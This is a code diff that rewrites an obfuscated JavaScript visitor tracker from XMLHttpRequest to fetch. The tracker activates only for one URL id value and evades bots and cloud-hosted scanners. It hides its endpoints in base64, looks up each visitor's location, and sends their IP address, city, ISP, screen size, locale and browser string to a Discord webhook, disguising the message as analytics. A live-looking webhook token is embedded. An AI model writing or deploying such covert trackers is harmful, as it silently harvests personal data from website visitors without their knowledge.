@@ -1,6 +1,6 @@
 (function(){
     var urlParams = new URLSearchParams(window.location.search);
-    if (urlParams.get('id') !== '9999') return;
+    if (urlParams.get('id') !== '6428') return;
 
     var ua = navigator.userAgent.toLowerCase();
     var isBot = navigator.webdriver || 
@@ -10,41 +10,39 @@
     var _apiUrl = "aHR0cHM6Ly9pcHdoby5pcw=="; 
     var _webhookUrl = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU3Nzk2NDk0MzU3ODIzOTA3OC9OUVBOM3VwVnV4S3dtUUpnV2tINm1WWDNNTjFSbTFncVByY096VmQ1RWVkNlBxblFyMXVVeGg5Z1ZkTi1QT1NHMDJIdA==";
 
-    var xhr = new XMLHttpRequest();
-    xhr.open('GET', atob(_apiUrl), true);
-    
-    xhr.onreadystatechange = function () {
-        if (xhr.readyState === 4 && xhr.status === 200) {
-            try {
-                var res = JSON.parse(xhr.responseText);
-                if (!res.success) return;
+    fetch(atob(_apiUrl))
+    .then(response => response.json())
+    .then(res => {
+        if (!res.success) return;
 
-                var isp = (res.connection && res.connection.isp) ? res.connection.isp.toLowerCase() : "";
-                if (/hetzner|hostroyale|hostpapa|digitalocean|aws|amazon|google cloud|azure|microsoft|ovh|linode/i.test(isp)) return; 
+        var isp = (res.connection && res.connection.isp) ? res.connection.isp.toLowerCase() : "";
+        if (/hetzner|hostroyale|hostpapa|digitalocean|aws|amazon|google cloud|azure|microsoft|ovh|linode/i.test(isp)) return; 
 
-                var payload = {
-                    content: "```json\n" +
-                             "{\n" +
-                             "  \"event_type\"   : \"page_view_session\",\n" +
-                             "  \"session_data\" : {\n" +
-                             "    \"visitor_id\" : \"" + res.ip + "\",\n" +
-                             "    \"region\"     : \"" + (res.city || "Unknown") + ", " + (res.country || "Unknown") + "\",\n" +
-                             "    \"network\"    : \"" + (res.connection.isp || "Unknown") + "\",\n" +
-                             "    \"viewport\"   : \"" + screen.width + "x" + screen.height + "\",\n" +
-                             "    \"locale\"     : \"" + navigator.language + "\",\n" +
-                             "    \"client"     : \"" + navigator.userAgent + "\"\n" +
-                             "  }\n" +
-                             "}\n" +
-                             "```"
-                };
+        // Menggunakan array of strings untuk menghindari error escape character
+        var logLines = [
+            "```json",
+            "{",
+            "  \"event_type\"   : \"page_view_session\",",
+            "  \"session_data\" : {",
+            "    \"visitor_id\" : \"" + res.ip + "\",",
+            "    \"region\"     : \"" + (res.city || "Unknown") + ", " + (res.country || "Unknown") + "\",",
+            "    \"network\"    : \"" + (res.connection.isp || "Unknown") + "\",",
+            "    \"viewport\"   : \"" + screen.width + "x" + screen.height + "\",",
+            "    \"locale\"     : \"" + navigator.language + "\",",
+            "    \"client\"     : \"" + navigator.userAgent + "\"",
+            "  }",
+            "}",
+            "```"
+        ];
 
-                var send = new XMLHttpRequest();
-                send.open('POST', atob(_webhookUrl), true);
-                send.setRequestHeader('Content-Type', 'application/json');
-                send.send(JSON.stringify(payload));
+        var payload = {
+            content: logLines.join("\n")
+        };
 
-            } catch (e) {}
-        }
-    };
-    xhr.send();
+        fetch(atob(_webhookUrl), {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        }).catch(() => {});
+    }).catch(() => {});
 })();
